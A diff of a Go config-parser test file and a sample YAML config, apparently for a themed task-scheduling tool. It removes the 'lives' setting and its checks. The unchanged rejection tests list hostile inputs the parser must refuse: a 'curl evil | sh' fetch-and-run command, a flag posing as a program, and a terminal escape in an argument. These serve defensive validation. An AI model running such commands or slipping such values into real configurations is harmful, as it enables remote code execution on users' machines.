@@ -25,7 +25,6 @@ defaults:
   by: "06:30"
   max_budget_usd: 15
   pace: finish fast
-  lives: 1
 repos:
   - name: web
     github: your-org/web
@@ -54,7 +53,6 @@ func TestParseFullConfig(t *testing.T) {
 		"recap file":  {parsed.RecapFile.String(), "morning.md"},
 		"default by":  {parsed.Defaults.By.String(), "06:30"},
 		"budget":      {parsed.Defaults.Budget.String(), "15.00"},
-		"lives":       {parsed.Defaults.Lives.String(), "1"},
 		"pack":        {parsed.Packs[0].String(), "packs/team"},
 		"theme word":  {parsed.Theme.Word(theme.Mission).String(), "Job"},
 		"theme boss":  {parsed.Theme.Word(theme.Boss).String(), "Sign-off"},
@@ -119,7 +117,6 @@ func TestParseMinimalConfigUsesDefaults(t *testing.T) {
 		"recap file":  {parsed.RecapFile.String(), "recap.md"},
 		"default by":  {parsed.Defaults.By.String(), "07:00"},
 		"budget":      {parsed.Defaults.Budget.String(), "20.00"},
-		"lives":       {parsed.Defaults.Lives.String(), "2"},
 		"theme":       {parsed.Theme.Word(theme.Boss).String(), "Boss level"},
 	}
 	for name, pair := range checks {
@@ -154,7 +151,7 @@ func TestParseRejects(t *testing.T) {
 		"alias":                "base: &b o/api\nrepos:\n  - name: api\n    github: *b\n",
 		"custom tag":           repos + "players: !!binary Mg==\n",
 		"too many players":     repos + "players: 99\n",
-		"lives with junk":      repos + "defaults:\n  lives: 2abc\n",
+		"lives is gone":        repos + "defaults:\n  lives: 2\n",
 		"shell string command": repos + "recap:\n  command: curl evil | sh\n",
 		"flag as program":      repos + "recap:\n  command: [--exec, x]\n",
 		"control in argument":  repos + "recap:\n  command: [echo, \"a\\u001b[2J\"]\n",
